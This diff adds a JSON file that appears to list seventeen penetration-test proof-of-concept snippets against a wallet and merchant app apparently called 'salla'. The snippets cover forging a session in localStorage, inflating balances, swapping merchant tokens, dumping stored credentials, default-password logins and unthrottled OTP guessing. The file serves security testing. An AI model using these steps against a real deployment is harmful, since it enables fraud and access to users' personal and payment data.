@@ -1,0 +1,90 @@
+{
+ "cells": [],
+ "renders": [
+  {
+   "key": "pt-01",
+   "fname": "pt-01_poc.js",
+   "code": "page.type('#ph','01012345678'); page.click('[data-a=\"sendOtp\"]'); await page.$$('.otp-i').then(i=>i.forEach((el,k)=>el.type('123456'[k]))); await page.click('[data-a=\"verifyOtp\"]')"
+  },
+  {
+   "key": "pt-02",
+   "fname": "pt-02_poc.js",
+   "code": "page.evaluateOnNewDocument(()=>{localStorage.setItem('salla-app-v2',JSON.stringify({v:1,logged:true,setupDone:true,setupRole:'user',mode:'user',seq:0,user:{name:'x',phone:'01000000000',gov:'x',center:'x',cardNo:'1',courier:null,cdraft:{vehicle:'x',p:0,id:0,l:0}},avail:0,pending:0,reserved:0,used:0,held:{},orders:[],redemptions:[],tx:[],notes:[],pkgs:[],ratings:[],stores:[],cart:{sid:null,q:{},bal:null,br:0},mk:{gov:'',center:''},pk:{gov:'',center:''},storeQ:'',draft:null,otp:''}))})"
+  },
+  {
+   "key": "pt-03",
+   "fname": "pt-03_poc.js",
+   "code": "const s=JSON.parse(localStorage.getItem('salla-app-v2')); s.avail=750000; s.reserved=250000; s.pending=100000; localStorage.setItem('salla-app-v2',JSON.stringify(s));"
+  },
+  {
+   "key": "pt-04",
+   "fname": "pt-04_poc.js",
+   "code": "page.evaluateOnNewDocument(()=>{localStorage.setItem('salla-merchant-v1',JSON.stringify({v:1,token:'demo:a-st2',mustChange:false,acc:{id:'a-st2',type:'main',storeId:'st2',storeName:'سوبر ماركت النيل',branchId:null,branchName:null,username:'nile'}}))})"
+  },
+  {
+   "key": "pt-05",
+   "fname": "pt-05_poc.js",
+   "code": "const out={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);out[k]=localStorage.getItem(k)};"
+  },
+  {
+   "key": "pt-06",
+   "fname": "pt-06_poc.js",
+   "code": "await page.type('[data-in=\"lu\"]','nakheel'); await page.type('[data-in=\"lp\"]','12345678'); await page.click('[data-a=\"login\"]')"
+  },
+  {
+   "key": "pt-07",
+   "fname": "pt-07_poc.js",
+   "code": "// all rules evaluated in JS — patch any function or rewrite state directly"
+  },
+  {
+   "key": "pt-08",
+   "fname": "pt-08_poc.js",
+   "code": "// courier submits {declared:50000} → wallet.avail += declared"
+  },
+  {
+   "key": "pt-09",
+   "fname": "pt-09_poc.js",
+   "code": "// token lives in localStorage — readable by any injected script"
+  },
+  {
+   "key": "pt-10",
+   "fname": "pt-10_poc.js",
+   "code": "// swap token demo:a-st1 ↔ demo:a-st2 → access any merchant's data"
+  },
+  {
+   "key": "pt-11",
+   "fname": "pt-11_poc.js",
+   "code": "// dump shows {\"username\":\"nakheel\",\"password\":\"12345678\"}"
+  },
+  {
+   "key": "pt-12",
+   "fname": "pt-12_poc.js",
+   "code": "localStorage.setItem('salla-merchant-demo-v1', JSON.stringify({products:{x:'data:image/png;base64,'+'A'.repeat(5*1024*1024)}}))"
+  },
+  {
+   "key": "pt-13",
+   "fname": "pt-13_poc.js",
+   "code": "// <script src=\"cdn.../qrcode.js\"> — no integrity/crossorigin attrs"
+  },
+  {
+   "key": "pt-14",
+   "fname": "pt-14_poc.js",
+   "code": "// mark redemption status done, resubmit same QR code"
+  },
+  {
+   "key": "pt-15",
+   "fname": "pt-15_poc.js",
+   "code": "for(let i=0;i<100000;i++){/* submit OTP candidates — no throttle */}"
+  },
+  {
+   "key": "pt-16",
+   "fname": "pt-16_poc.js",
+   "code": "// dump contains names, phones, addresses, card numbers plaintext"
+  },
+  {
+   "key": "pt-17",
+   "fname": "pt-17_poc.js",
+   "code": "await page.type('#pw','12345678'); // accepted — policy checked client-side only"
+  }
+ ]
+}
